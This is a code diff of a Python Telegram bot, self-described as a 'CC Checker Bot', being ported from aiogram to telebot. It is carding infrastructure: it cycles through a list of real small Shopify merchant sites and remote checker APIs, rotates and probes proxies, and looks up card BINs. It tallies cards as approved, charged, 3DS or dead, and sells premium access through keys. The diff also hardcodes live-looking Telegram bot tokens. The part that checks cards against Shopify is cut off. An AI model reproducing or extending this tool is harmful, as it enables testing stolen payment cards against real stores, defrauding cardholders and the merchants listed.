@@ -1,49 +1,25 @@
 #!/usr/bin/env python3
 """
-╔══════════════════════════════════════╗
-║   SHOPI_V7 — CC Checker Bot          ║
-║   Owner : @zyeleo  │ Chan: @zyeleos  ║
-║   Engine: aiogram 3.x (async)        ║
-╚══════════════════════════════════════╝
-
-V7.3 — Shopify-only. AU gate removed.
-  • asyncio.Lock() crash fixed (now threading.Lock for file ops)
-  • Error cards retried 3x before counted as error.
-  • Every crash path wrapped — polling never dies.
-  • Dashboard price row fixed, hit builder robust.
-  • Callback handlers hardened, FSM safe, file IO guarded.
+SHOPI_V8 — CC Checker Bot (telebot, stable)
+Owner : @zyeleo  |  Chan: @zyeleos
 """
 import asyncio, io, itertools, json, logging, os, random, re, sqlite3
-import string, threading, time
+import string, threading, time, uuid
 from datetime import datetime, timezone, timedelta
 from html import escape as _html_escape
 from typing import Optional
 
 import aiohttp
 import requests
+import telebot
+from telebot import types
 
-from aiogram import Bot, Dispatcher, Router, F, types
-from aiogram.client.default import DefaultBotProperties
-from aiogram.enums import ParseMode
-from aiogram.exceptions import TelegramConflictError, TelegramAPIError
-from aiogram.filters import Command, CommandStart
-from aiogram.fsm.context import FSMContext
-from aiogram.fsm.state import State, StatesGroup
-from aiogram.fsm.storage.memory import MemoryStorage
-from aiogram.types import (
-    Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton,
-    BufferedInputFile,
-)
-from aiogram.utils.keyboard import InlineKeyboardBuilder
-
-# ══════════════════════════════════════════════════════════════════════════════
-# CONFIG
-# ══════════════════════════════════════════════════════════════════════════════
-BOT_TOKEN   = os.environ.get("BOT_TOKEN",  "9239681137:AAHrQfhNAVIjdsA15XX5OXeviBBnbz9XfZ4")
-ADMIN_IDS   = [int(x) for x in os.environ.get("ADMIN_IDS", "6566026385").split(",") if x.strip().isdigit()]
-BOT_NAME    = "ZYELEO_SHOPIv7"
-OWNER_TG    = "@zyeleo"
-OWNER_CHAN  = "@zyeleos"
+# ── config ───────────────────────────────────────────────────────────────────
+BOT_TOKEN  = os.environ.get("BOT_TOKEN", "9239681137:AAEPOsxILPnKgt6TlqiCFrE3U1S8oVtE_uo")
+ADMIN_IDS  = [int(x) for x in os.environ.get("ADMIN_IDS", "6566026385").split(",") if x.strip().isdigit()]
+BOT_NAME   = "SHOPI_V8"
+OWNER_TG   = "@zyeleo"
+OWNER_CHAN = "@zyeleos"
 
 API_TIMEOUT         = 60
 MAX_THREADS         = 10
@@ -54,130 +30,86 @@ PROXY_PROBE_URL     = "https://api.ipify.org"
 PROXY_PROBE_TIMEOUT = 8
 PROXY_PROBE_PASSES  = 5
 PROXY_SWEEP_SECS    = 3600
-API_HEALTH_SECS     = 600
 IST                 = timezone(timedelta(hours=5, minutes=30))
 
-WELCOME_KEY_PLAN    = "premium"
-WELCOME_KEY_DAYS    = 1
-WELCOME_KEY_MAX_U   = 1
+WELCOME_KEY_PLAN  = "premium"
+WELCOME_KEY_DAYS  = 1
+WELCOME_KEY_MAX_U = 1
 
 F_SITES = "sites.json"
 F_APIS  = "api.json"
 F_PROXY = "proxy.json"
 
-# --- threading locks for file I/O (sync, no event-loop dependency) ---
-_file_locks = {
-    F_SITES: threading.Lock(),
-    F_APIS:  threading.Lock(),
-    F_PROXY: threading.Lock(),
-}
-
 SEED_APIS = [
-    "https://zyeleo-api.onrender.com",
-    "https://zyeleo-api-1.onrender.com",
-    "https://zyeleo-api-1-mslc.onrender.com",
-    "https://zyeleo-api-3.onrender.com",
-    "https://zyeleo-api-4.onrender.com",
-    "https://zyeleo-api-5.onrender.com",
-    "https://zyeleo-api-6.onrender.com",
-    "https://zyeleo-api-7.onrender.com",
-    "https://zyeleo-api-8.onrender.com",
-    "https://zyeleo-api-9.onrender.com",
-    "https://zyeleo-api-10.onrender.com",
-    "https://zyeleo-api-11.onrender.com",
-    "https://zyeleo-api-12.onrender.com",
-    "https://zyeleo-api2.onrender.com",
+    "https://zyeleo-api.onrender.com", "https://zyeleo-api-1.onrender.com",
+    "https://zyeleo-api-1-mslc.onrender.com", "https://zyeleo-api-3.onrender.com",
+    "https://zyeleo-api-4.onrender.com", "https://zyeleo-api-5.onrender.com",
+    "https://zyeleo-api-6.onrender.com", "https://zyeleo-api-7.onrender.com",
+    "https://zyeleo-api-8.onrender.com", "https://zyeleo-api-9.onrender.com",
+    "https://zyeleo-api-10.onrender.com", "https://zyeleo-api-11.onrender.com",
+    "https://zyeleo-api-12.onrender.com", "https://zyeleo-api2.onrender.com",
     "https://zyeleo-api3.onrender.com",
 ]
 
 SEED_SITES = [
-    "https://bookshelfthomasville.com",
-    "https://cboystv.com",
-    "https://askunclejack.com",
-    "https://aprimitiveplacemagazine.com",
-    "https://clumpies.com",
-    "https://christ-in-youth.myshopify.com",
-    "https://crownline-apparel.myshopify.com",
-    "https://eclipsegrafx.myshopify.com",
-    "https://coronadobrewing.com",
-    "https://erikakellybooks.com",
-    "https://goddess-creations-8093.myshopify.com",
-    "https://ezrapress.ca",
-    "https://ipibooks.com",
-    "https://jauntcoffee.com",
-    "https://just-t.com",
-    "https://impactgel.com",
-    "https://lilsweettreat.com",
-    "https://makeup101.com",
-    "https://mama-meals.com",
-    "https://magneticjewelrysupply.myshopify.com",
-    "https://momoslimes.com",
-    "https://nicolefiorina.com",
-    "https://sandiegowavefc.store",
-    "https://recapmasonjars.com",
+    "https://bookshelfthomasville.com", "https://cboystv.com",
+    "https://askunclejack.com", "https://aprimitiveplacemagazine.com",
+    "https://clumpies.com", "https://christ-in-youth.myshopify.com",
+    "https://crownline-apparel.myshopify.com", "https://eclipsegrafx.myshopify.com",
+    "https://coronadobrewing.com", "https://erikakellybooks.com",
+    "https://goddess-creations-8093.myshopify.com", "https://ezrapress.ca",
+    "https://ipibooks.com", "https://jauntcoffee.com", "https://just-t.com",
+    "https://impactgel.com", "https://lilsweettreat.com", "https://makeup101.com",
+    "https://mama-meals.com", "https://magneticjewelrysupply.myshopify.com",
+    "https://momoslimes.com", "https://nicolefiorina.com",
+    "https://sandiegowavefc.store", "https://recapmasonjars.com",
     "https://picapicatx.com",
 ]
 
-# ══════════════════════════════════════════════════════════════════════════════
-# FILE PERSISTENCE  (all sync — no asyncio involved)
-# ══════════════════════════════════════════════════════════════════════════════
-def _read_lines(path: str) -> list[str]:
-    try:
-        if not os.path.exists(path): return []
-        with open(path, "r", encoding="utf-8") as f:
-            return [l.strip() for l in f if l.strip()]
-    except Exception:
-        return []
-
-def _write_lines(path: str, lines: list[str]):
-    try:
-        tmp = path + ".tmp"
-        with open(tmp, "w", encoding="utf-8") as f:
-            for l in lines:
-                f.write(l + "\n")
-        os.replace(tmp, path)
-    except Exception as e:
-        log.warning(f"_write_lines({path}): {e}")
-
-def _append_line(path: str, line: str) -> bool:
-    line = line.strip()
-    if not line: return False
-    existing = _read_lines(path)
-    if line in existing: return False
-    existing.append(line)
-    _write_lines(path, existing)
-    return True
-
-def _remove_line(path: str, line: str) -> bool:
-    line = line.strip()
-    existing = _read_lines(path)
-    if line not in existing: return False
-    existing = [x for x in existing if x != line]
-    _write_lines(path, existing)
-    return True
-
-def _seed_files_if_missing():
-    try:
-        if not os.path.exists(F_SITES) or not _read_lines(F_SITES):
-            _write_lines(F_SITES, SEED_SITES)
-        if not os.path.exists(F_APIS) or not _read_lines(F_APIS):
-            _write_lines(F_APIS, SEED_APIS)
-        if not os.path.exists(F_PROXY):
-            _write_lines(F_PROXY, [])
-    except Exception as e:
-        log.warning(f"seed: {e}")
-
-# ══════════════════════════════════════════════════════════════════════════════
-# LOGGING
-# ══════════════════════════════════════════════════════════════════════════════
+# ── logging ──────────────────────────────────────────────────────────────────
 logging.basicConfig(format="%(asctime)s [%(levelname)s] %(message)s", level=logging.INFO)
 log = logging.getLogger(__name__)
 
-_seed_files_if_missing()
+# ── file persistence ─────────────────────────────────────────────────────────
+_flocks = {F_SITES: threading.Lock(), F_APIS: threading.Lock(), F_PROXY: threading.Lock()}
 
-# ══════════════════════════════════════════════════════════════════════════════
-# SMALL-CAPS
-# ══════════════════════════════════════════════════════════════════════════════
+def _read_lines(p):
+    try:
+        if not os.path.exists(p): return []
+        with open(p, "r", encoding="utf-8") as f:
+            return [l.strip() for l in f if l.strip()]
+    except Exception: return []
+
+def _write_lines(p, lines):
+    try:
+        tmp = p + ".tmp"
+        with open(tmp, "w", encoding="utf-8") as f:
+            for l in lines: f.write(l + "\n")
+        os.replace(tmp, p)
+    except Exception as e: log.warning(f"_write {p}: {e}")
+
+def _append_line(p, line):
+    line = (line or "").strip()
+    if not line: return False
+    with _flocks[p]:
+        ex = _read_lines(p)
+        if line in ex: return False
+        ex.append(line); _write_lines(p, ex); return True
+
+def _remove_line(p, line):
+    with _flocks[p]:
+        ex = _read_lines(p)
+        if line not in ex: return False
+        _write_lines(p, [x for x in ex if x != line]); return True
+
+def _seed():
+    if not os.path.exists(F_SITES) or not _read_lines(F_SITES): _write_lines(F_SITES, SEED_SITES)
+    if not os.path.exists(F_APIS) or not _read_lines(F_APIS): _write_lines(F_APIS, SEED_APIS)
+    if not os.path.exists(F_PROXY): _write_lines(F_PROXY, [])
+
+_seed()
+
+# ── small caps + ui ──────────────────────────────────────────────────────────
 SMALL_CAPS = str.maketrans({
     'a':'ᴀ','b':'ʙ','c':'ᴄ','d':'ᴅ','e':'ᴇ','f':'ꜰ','g':'ɢ','h':'ʜ','i':'ɪ',
     'j':'ᴊ','k':'ᴋ','l':'ʟ','m':'ᴍ','n':'ɴ','o':'ᴏ','p':'ᴘ','q':'ǫ','r':'ʀ',
@@ -186,47 +118,35 @@ SMALL_CAPS = str.maketrans({
     'J':'ᴊ','K':'ᴋ','L':'ʟ','M':'ᴍ','N':'ɴ','O':'ᴏ','P':'ᴘ','Q':'ǫ','R':'ʀ',
     'S':'ꜱ','T':'ᴛ','U':'ᴜ','V':'ᴠ','W':'ᴡ','X':'x','Y':'ʏ','Z':'ᴢ',
 })
+def to_styled(t): return _html_escape(t.translate(SMALL_CAPS))
 
-def to_styled(text: str) -> str:
-    return _html_escape(text.translate(SMALL_CAPS))
+class Btn(types.InlineKeyboardButton):
+    def __init__(self, *a, style="", **k):
+        super().__init__(*a, **k)
+        if style: self._style = style
+    def to_dict(self):
+        d = super().to_dict()
+        if getattr(self, "_style", ""): d["style"] = self._style
+        return d
 
-# ══════════════════════════════════════════════════════════════════════════════
-# UI
-# ══════════════════════════════════════════════════════════════════════════════
 D1 = "━━━━━━━━━━━━━━━━━━━━"
 D2 = "────────────────────"
 
-def panel(title: str, body: str, footer: str = "") -> str:
-    lines = [f"<blockquote><b>{D1}", f"⚡ {title}", f"{D1}", body]
-    if footer:
-        lines += [D2, footer]
-    lines.append(f"{D1}</b></blockquote>")
-    return "\n".join(lines)
+def panel(title, body, footer=""):
+    L = [f"<blockquote><b>{D1}", f"⚡ {title}", f"{D1}", body]
+    if footer: L += [D2, footer]
+    L.append(f"{D1}</b></blockquote>")
+    return "\n".join(L)
 
-def ist_now() -> str:
-    return datetime.now(IST).strftime("%I:%M:%S %p IST")
-
-def ist_elapsed(ts: int) -> str:
+def ist_now(): return datetime.now(IST).strftime("%I:%M:%S %p IST")
+def ist_elapsed(ts):
     try:
-        s = int(time.time()) - int(ts or 0)
-        if s < 0: s = 0
+        s = max(0, int(time.time()) - int(ts or 0))
         return f"{s//3600:02d}:{(s%3600)//60:02d}:{s%60:02d}"
-    except Exception:
-        return "00:00:00"
+    except Exception: return "00:00:00"
 
-def btn(text: str, cb: str = None, url: str = None, style: str = None) -> InlineKeyboardButton:
-    kw = {"text": text}
-    if cb:  kw["callback_data"] = cb
-    if url: kw["url"] = url
-    try:
-        return InlineKeyboardButton(**kw, style=style) if style else InlineKeyboardButton(**kw)
-    except Exception:
-        return InlineKeyboardButton(**kw)
-
-# ══════════════════════════════════════════════════════════════════════════════
-# DATABASE
-# ══════════════════════════════════════════════════════════════════════════════
-DB   = "shopii_v7.db"
+# ── db ───────────────────────────────────────────────────────────────────────
+DB = "shopii_v8.db"
 _dbl = threading.Lock()
 
 def dbc():
@@ -235,50 +155,43 @@ def dbc():
     return c
 
 def db_init():
-    try:
-        with dbc() as c:
-            c.executescript("""
-            CREATE TABLE IF NOT EXISTS users (
-                uid INTEGER PRIMARY KEY, username TEXT,
-                plan TEXT DEFAULT 'free', expires INTEGER DEFAULT 0,
-                created INTEGER DEFAULT 0
-            );
-            CREATE TABLE IF NOT EXISTS keys (
-                key TEXT PRIMARY KEY, plan TEXT, days INTEGER, max_users INTEGER,
-                used INTEGER DEFAULT 0, created_by INTEGER, created INTEGER
-            );
-            CREATE TABLE IF NOT EXISTS key_redeems (
-                key TEXT, uid INTEGER, ts INTEGER, PRIMARY KEY(key, uid)
-            );
-            CREATE TABLE IF NOT EXISTS sessions (
-                uid INTEGER PRIMARY KEY,
-                checked INTEGER DEFAULT 0, approved INTEGER DEFAULT 0,
-                charged INTEGER DEFAULT 0, threeds INTEGER DEFAULT 0,
-                dead INTEGER DEFAULT 0, errors INTEGER DEFAULT 0,
-                start_ts INTEGER DEFAULT 0, active INTEGER DEFAULT 0,
-                msg_id INTEGER DEFAULT 0, chat_id INTEGER DEFAULT 0
-            );
-            CREATE TABLE IF NOT EXISTS usage (
-                uid INTEGER, date TEXT,
-                bulk INTEGER DEFAULT 0, single INTEGER DEFAULT 0,
-                PRIMARY KEY(uid,date)
-            );
-            CREATE TABLE IF NOT EXISTS bin_cache (
-                b6 TEXT PRIMARY KEY, info TEXT, ts INTEGER
-            );
-            """)
-    except Exception as e:
-        log.error(f"db_init: {e}")
+    with dbc() as c:
+        c.executescript("""
+        CREATE TABLE IF NOT EXISTS users (
+            uid INTEGER PRIMARY KEY, username TEXT,
+            plan TEXT DEFAULT 'free', expires INTEGER DEFAULT 0, created INTEGER DEFAULT 0
+        );
+        CREATE TABLE IF NOT EXISTS keys (
+            key TEXT PRIMARY KEY, plan TEXT, days INTEGER, max_users INTEGER,
+            used INTEGER DEFAULT 0, created_by INTEGER, created INTEGER
+        );
+        CREATE TABLE IF NOT EXISTS key_redeems (
+            key TEXT, uid INTEGER, ts INTEGER, PRIMARY KEY(key, uid)
+        );
+        CREATE TABLE IF NOT EXISTS sessions (
+            uid INTEGER PRIMARY KEY,
+            checked INTEGER DEFAULT 0, approved INTEGER DEFAULT 0,
+            charged INTEGER DEFAULT 0, threeds INTEGER DEFAULT 0,
+            dead INTEGER DEFAULT 0, errors INTEGER DEFAULT 0,
+            start_ts INTEGER DEFAULT 0, active INTEGER DEFAULT 0,
+            msg_id INTEGER DEFAULT 0, chat_id INTEGER DEFAULT 0
+        );
+        CREATE TABLE IF NOT EXISTS usage (
+            uid INTEGER, date TEXT, bulk INTEGER DEFAULT 0, single INTEGER DEFAULT 0,
+            PRIMARY KEY(uid,date)
+        );
+        CREATE TABLE IF NOT EXISTS bin_cache (b6 TEXT PRIMARY KEY, info TEXT, ts INTEGER);
+        """)
 
 db_init()
 
-def db_upsert_user(uid, uname):
+def db_upsert_user(uid, u):
     try:
         with _dbl, dbc() as c:
             c.execute("""INSERT INTO users(uid,username,created) VALUES(?,?,?)
                          ON CONFLICT(uid) DO UPDATE SET username=excluded.username""",
-                      (uid, uname or str(uid), int(time.time())))
-    except Exception as e: log.warning(f"upsert_user: {e}")
+                      (uid, u or str(uid), int(time.time())))
+    except Exception: pass
 
 def db_get_user(uid):
     try:
@@ -287,76 +200,61 @@ def db_get_user(uid):
 
 def db_set_plan(uid, plan, days):
     try:
-        exp = int(time.time()) + days * 86400
         with _dbl, dbc() as c:
-            c.execute("UPDATE users SET plan=?,expires=? WHERE uid=?", (plan,exp,uid))
-    except Exception as e: log.warning(f"set_plan: {e}")
+            c.execute("UPDATE users SET plan=?,expires=? WHERE uid=?",
+                      (plan, int(time.time()) + days*86400, uid))
+    except Exception: pass
 
 def db_is_premium(uid):
     try:
         if uid in ADMIN_IDS: return True
         u = db_get_user(uid)
         if not u: return False
-        return u["plan"] in ("premium","admin") and (u["expires"]==0 or u["expires"] > int(time.time()))
+        return u["plan"] in ("premium","admin") and (u["expires"]==0 or u["expires"]>int(time.time()))
     except Exception: return False
 
 def db_plan_label(uid):
     try:
         if uid in ADMIN_IDS: return "👑 Aᴅᴍɪɴ"
         u = db_get_user(uid)
-        if u and u["plan"] in ("premium","admin") and (u["expires"]==0 or u["expires"] > int(time.time())):
+        if u and u["plan"] in ("premium","admin") and (u["expires"]==0 or u["expires"]>int(time.time())):
             return "💎 Pʀᴇᴍɪᴜᴍ"
     except Exception: pass
     return "🆓 Fʀᴇᴇ"
 
-def db_save_key(key, plan, days, max_u, uid):
+def db_save_key(k, plan, days, mx, uid):
     try:
         with _dbl, dbc() as c:
             c.execute("INSERT INTO keys VALUES(?,?,?,?,0,?,?)",
-                      (key,plan,days,max_u,uid,int(time.time())))
-    except Exception as e: log.warning(f"save_key: {e}")
+                      (k,plan,days,mx,uid,int(time.time())))
+    except Exception: pass
 
 def db_redeem_key(key, uid):
     try:
         with _dbl, dbc() as c:
             row = c.execute("SELECT * FROM keys WHERE key=?", (key,)).fetchone()
             if not row: return None, "invalid"
-            already = c.execute("SELECT 1 FROM key_redeems WHERE key=? AND uid=?",
-                                (key, uid)).fetchone()
-            if already: return None, "already_redeemed_by_you"
-            used = c.execute("SELECT COUNT(*) FROM key_redeems WHERE key=?",
-                             (key,)).fetchone()[0]
+            if c.execute("SELECT 1 FROM key_redeems WHERE key=? AND uid=?", (key, uid)).fetchone():
+                return None, "already"
+            used = c.execute("SELECT COUNT(*) FROM key_redeems WHERE key=?", (key,)).fetchone()[0]
             if used >= row["max_users"]: return None, "used"
-            c.execute("INSERT INTO key_redeems(key,uid,ts) VALUES(?,?,?)",
-                      (key, uid, int(time.time())))
-            c.execute("UPDATE keys SET used = used + 1 WHERE key=?", (key,))
+            c.execute("INSERT INTO key_redeems(key,uid,ts) VALUES(?,?,?)", (key,uid,int(time.time())))
+            c.execute("UPDATE keys SET used=used+1 WHERE key=?", (key,))
             return dict(row), "ok"
-    except Exception as e:
-        log.warning(f"redeem_key: {e}")
-        return None, "error"
+    except Exception: return None, "error"
 
-def db_gen_public_key(uid):
+def db_gen_welcome_key(uid):
     try:
         with _dbl, dbc() as c:
-            hit = c.execute("SELECT 1 FROM key_redeems WHERE uid=?", (uid,)).fetchone()
-            if hit: return None
-            slug = "SOLO" if WELCOME_KEY_MAX_U == 1 else "PUBLIC"
-            rand = "".join(random.choices(string.ascii_uppercase+string.digits, k=8))
-            k = f"{slug}-{rand}-{WELCOME_KEY_DAYS}D-{WELCOME_KEY_MAX_U}U"
+            if c.execute("SELECT 1 FROM key_redeems WHERE uid=?", (uid,)).fetchone():
+                return None
+            k = f"SOLO-{''.join(random.choices(string.ascii_uppercase+string.digits, k=8))}-{WELCOME_KEY_DAYS}D-{WELCOME_KEY_MAX_U}U"
             c.execute("INSERT INTO keys VALUES(?,?,?,?,0,?,?)",
                       (k, WELCOME_KEY_PLAN, WELCOME_KEY_DAYS, WELCOME_KEY_MAX_U, 0, int(time.time())))
             return k
-    except Exception as e:
-        log.warning(f"gen_public_key: {e}")
-        return None
+    except Exception: return None
 
-def db_recent_keys(limit=30):
-    try:
-        with dbc() as c:
-            return c.execute("SELECT * FROM keys ORDER BY created DESC LIMIT ?", (limit,)).fetchall()
-    except Exception: return []
-
-def db_session_init(uid, chat_id, msg_id):
+def db_session_init(uid, cid, mid):
     try:
         with _dbl, dbc() as c:
             c.execute("""INSERT INTO sessions(uid,checked,approved,charged,threeds,dead,errors,start_ts,active,msg_id,chat_id)
@@ -364,13 +262,13 @@ def db_session_init(uid, chat_id, msg_id):
                          ON CONFLICT(uid) DO UPDATE SET
                          checked=0,approved=0,charged=0,threeds=0,dead=0,errors=0,
                          start_ts=excluded.start_ts,active=1,msg_id=excluded.msg_id,chat_id=excluded.chat_id""",
-                      (uid,int(time.time()),msg_id,chat_id))
-    except Exception as e: log.warning(f"session_init: {e}")
+                      (uid,int(time.time()),mid,cid))
+    except Exception: pass
 
-def db_session_tick(uid, field):
+def db_session_tick(uid, f):
     try:
         with _dbl, dbc() as c:
-            c.execute(f"UPDATE sessions SET {field}={field}+1,checked=checked+1 WHERE uid=?", (uid,))
+            c.execute(f"UPDATE sessions SET {f}={f}+1,checked=checked+1 WHERE uid=?", (uid,))
     except Exception: pass
 
 def db_session_close(uid):
@@ -384,16 +282,6 @@ def db_session_get(uid):
         with dbc() as c: return c.execute("SELECT * FROM sessions WHERE uid=?", (uid,)).fetchone()
     except Exception: return None
 
-def db_add_usage(uid, is_bulk, count=1):
-    try:
-        if db_is_premium(uid): return
-        today = datetime.now(IST).strftime("%Y-%m-%d")
-        with _dbl, dbc() as c:
-            c.execute("INSERT OR IGNORE INTO usage(uid,date) VALUES(?,?)", (uid,today))
-            field = "bulk" if is_bulk else "single"
-            c.execute(f"UPDATE usage SET {field}={field}+? WHERE uid=? AND date=?", (count,uid,today))
-    except Exception: pass
-
 def db_stats():
     try:
         with dbc() as c:
@@ -402,8 +290,7 @@ def db_stats():
                            (int(time.time()),)).fetchone()[0]
             tk = c.execute("SELECT COUNT(*) FROM keys").fetchone()[0]
         return tu, tp, tk
-    except Exception:
-        return 0, 0, 0
+    except Exception: return 0,0,0
 
 def db_all_users():
     try:
@@ -413,16 +300,14 @@ def db_all_users():
 
 def db_all_uids():
     try:
-        with dbc() as c:
-            return [r["uid"] for r in c.execute("SELECT uid FROM users").fetchall()]
+        with dbc() as c: return [r["uid"] for r in c.execute("SELECT uid FROM users").fetchall()]
     except Exception: return []
 
 def db_bin_get(b6):
     try:
         with dbc() as c:
-            row = c.execute("SELECT info, ts FROM bin_cache WHERE b6=?", (b6,)).fetchone()
-            if row and (time.time() - row["ts"]) < 86400 * 7:
-                return row["info"]
+            r = c.execute("SELECT info, ts FROM bin_cache WHERE b6=?", (b6,)).fetchone()
+            if r and (time.time()-r["ts"]) < 86400*7: return r["info"]
     except Exception: pass
     return None
 
@@ -433,1429 +318,880 @@ def db_bin_set(b6, info):
                       (b6, info, int(time.time())))
     except Exception: pass
 
-# ══════════════════════════════════════════════════════════════════════════════
-# RUNTIME STATE
-# ══════════════════════════════════════════════════════════════════════════════
-_api_lock   = threading.Lock()
-_site_lock  = threading.Lock()
-_api_cycle  = None
+# ── runtime ──────────────────────────────────────────────────────────────────
+_api_lock  = threading.Lock()
+_site_lock = threading.Lock()
+_api_cycle = None
 _site_cycle = None
-
-_bulk_active:   dict[int, bool]           = {}
-_bulk_stop:     dict[int, threading.Event] = {}
-_running_tasks: dict[int, set]             = {}
-_user_cards:    dict[int, dict]            = {}
-
-_api_alive:  dict[str, bool] = {}
-_api_fails:  dict[str, int]  = {}
-_api_lastp:  dict[str, int]  = {}
+_bulk_active: dict = {}
+_bulk_stop:   dict = {}
+_user_state:  dict = {}
+_api_alive:   dict = {}
+_api_fails:   dict = {}
 
 def _refresh_api():
     global _api_cycle
-    try:
-        with _api_lock:
-            urls = [u for u in _read_lines(F_APIS) if _api_alive.get(u, True)]
-            _api_cycle = itertools.cycle(urls) if urls else None
-    except Exception: pass
+    with _api_lock:
+        urls = [u for u in _read_lines(F_APIS) if _api_alive.get(u, True)]
+        _api_cycle = itertools.cycle(urls) if urls else None
 
-def _next_api() -> str:
-    try:
-        with _api_lock:
-            if _api_cycle is None: _refresh_api()
-            try: return next(_api_cycle) if _api_cycle else ""
-            except StopIteration: return ""
-    except Exception: return ""
+def _next_api():
+    with _api_lock:
+        if _api_cycle is None: _refresh_api()
+        try: return next(_api_cycle) if _api_cycle else ""
+        except StopIteration: return ""
 
-def _refresh_sites():
+def _refresh_site():
     global _site_cycle
-    try:
-        with _site_lock:
-            urls = _read_lines(F_SITES)
-            _site_cycle = itertools.cycle(urls) if urls else None
-    except Exception: pass
+    with _site_lock:
+        urls = _read_lines(F_SITES)
+        _site_cycle = itertools.cycle(urls) if urls else None
 
-def _next_site() -> str:
-    try:
-        with _site_lock:
-            if _site_cycle is None: _refresh_sites()
-            try: return next(_site_cycle) if _site_cycle else ""
-            except StopIteration: return ""
-    except Exception: return ""
-
-def _mark_api(url: str, alive: bool):
-    try:
-        _api_alive[url] = alive
-        if alive:
-            _api_fails[url] = 0
-        else:
-            _api_fails[url] = _api_fails.get(url, 0) + 1
-        _api_lastp[url] = int(time.time())
-        _refresh_api()
-    except Exception: pass
+def _next_site():
+    with _site_lock:
+        if _site_cycle is None: _refresh_site()
+        try: return next(_site_cycle) if _site_cycle else ""
+        except StopIteration: return ""
 
 for u in _read_lines(F_APIS):
-    _api_alive.setdefault(u, True)
-    _api_fails.setdefault(u, 0)
-    _api_lastp.setdefault(u, 0)
-_refresh_api()
-_refresh_sites()
+    _api_alive.setdefault(u, True); _api_fails.setdefault(u, 0)
+_refresh_api(); _refresh_site()
 
-# ══════════════════════════════════════════════════════════════════════════════
-# PROXY UTILS
-# ══════════════════════════════════════════════════════════════════════════════
-def normalise_proxy(raw: str) -> str:
-    try:
-        raw = raw.strip()
-        if not raw: return ""
-        if re.match(r"^[a-z]+://", raw, re.I): return raw
-        if "@" in raw: return "http://" + raw
-        parts = raw.split(":")
-        if len(parts) == 4: return f"http://{parts[2]}:{parts[3]}@{parts[0]}:{parts[1]}"
-        if len(parts) == 2: return "http://" + raw
-        return raw
-    except Exception: return ""
+# ── proxy ────────────────────────────────────────────────────────────────────
+def normalise_proxy(raw):
+    raw = (raw or "").strip()
+    if not raw: return ""
+    if re.match(r"^[a-z]+://", raw, re.I): return raw
+    if "@" in raw: return "http://" + raw
+    parts = raw.split(":")
+    if len(parts) == 4: return f"http://{parts[2]}:{parts[3]}@{parts[0]}:{parts[1]}"
+    if len(parts) == 2: return "http://" + raw
+    return raw
 
-async def _probe_proxy_once(proxy: str) -> bool:
+async def _probe_proxy_once(p):
     try:
         async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=PROXY_PROBE_TIMEOUT)) as s:
-            async with s.get(PROXY_PROBE_URL, proxy=proxy) as r:
+            async with s.get(PROXY_PROBE_URL, proxy=p) as r:
                 return 200 <= r.status < 300
-    except Exception:
-        return False
+    except Exception: return False
 
-async def _probe_proxy(proxy: str) -> bool:
+async def _probe_proxy(p):
     ok = 0
     for _ in range(PROXY_PROBE_PASSES):
-        try:
-            if await _probe_proxy_once(proxy): ok += 1
-        except Exception: pass
+        if await _probe_proxy_once(p): ok += 1
         await asyncio.sleep(0.15)
     return ok >= 3
 
-# ══════════════════════════════════════════════════════════════════════════════
-# BIN LOOKUP
-# ══════════════════════════════════════════════════════════════════════════════
-def _extract_b6(text: str) -> str:
-    try:
-        if not text: return ""
-        t = text.strip()
-        parts = re.split(r"[|\s:/]+", t)
-        cand = parts[0].strip()
-        if cand.isdigit() and 6 <= len(cand) <= 19: return cand[:6]
-        m = re.search(r"\d{6,19}", t)
-        return m.group(0)[:6] if m else ""
-    except Exception: return ""
+# ── bin ──────────────────────────────────────────────────────────────────────
+def _extract_b6(t):
+    if not t: return ""
+    t = t.strip()
+    cand = re.split(r"[|\s:/]+", t)[0].strip()
+    if cand.isdigit() and 6 <= len(cand) <= 19: return cand[:6]
+    m = re.search(r"\d{6,19}", t)
+    return m.group(0)[:6] if m else ""
 
-async def _lookup_bin(b6: str) -> str:
-    try:
-        b6 = b6[:6]
-        if not b6.isdigit() or len(b6) < 6: return "Invalid BIN"
-        cached = db_bin_get(b6)
-        if cached: return cached
-        urls = [f"https://lookup.binlist.net/{b6}", f"https://bins.antipublic.cc/bins/{b6}"]
-        for u in urls:
-            try:
-                async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=6)) as s:
-                    async with s.get(u, headers={"Accept-Version":"3","User-Agent":"Mozilla/5.0"}) as r:
-                        if r.status != 200: continue
-                        d = await r.json(content_type=None)
-                        if not d: continue
-                        scheme  = (d.get("scheme") or d.get("brand") or "").upper()
-                        bank    = (d.get("bank") or {}).get("name","") if isinstance(d.get("bank"), dict) else (d.get("bank","") or "")
-                        country = (d.get("country") or {}).get("name","") if isinstance(d.get("country"), dict) else (d.get("country","") or "")
-                        emoji   = (d.get("country") or {}).get("emoji","") if isinstance(d.get("country"), dict) else ""
-                        brand   = d.get("brand","") or ""
-                        typ     = d.get("type","") or ""
-                        level   = d.get("level","") or ""
-                        bits = [x for x in [scheme, level.title(), typ.title(), brand.title(), bank, country, emoji] if x]
-                        info = " ▸ ".join(bits) or "Unknown"
-                        db_bin_set(b6, info)
-                        return info
-            except Exception:
-                continue
-    except Exception: pass
+async def _lookup_bin(b6):
+    b6 = b6[:6]
+    if not b6.isdigit() or len(b6) < 6: return "Invalid BIN"
+    cached = db_bin_get(b6)
+    if cached: return cached
+    for u in (f"https://lookup.binlist.net/{b6}", f"https://bins.antipublic.cc/bins/{b6}"):
+        try:
+            async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=6)) as s:
+                async with s.get(u, headers={"Accept-Version":"3","User-Agent":"Mozilla/5.0"}) as r:
+                    if r.status != 200: continue
+                    d = await r.json(content_type=None)
+                    if not d: continue
+                    scheme = (d.get("scheme") or d.get("brand") or "").upper()
+                    bank   = (d.get("bank") or {}).get("name","") if isinstance(d.get("bank"), dict) else (d.get("bank","") or "")
+                    country= (d.get("country") or {}).get("name","") if isinstance(d.get("country"), dict) else (d.get("country","") or "")
+                    emoji  = (d.get("country") or {}).get("emoji","") if isinstance(d.get("country"), dict) else ""
+                    bits = [x for x in [scheme, (d.get("brand") or "").title(), bank, country, emoji] if x]
+                    info = " ▸ ".join(bits) or "Unknown"
+                    db_bin_set(b6, info); return info
+        except Exception: continue
     return "Unknown"
 
-# ══════════════════════════════════════════════════════════════════════════════
-# SHOPIFY
-# ══════════════════════════════════════════════════════════════════════════════
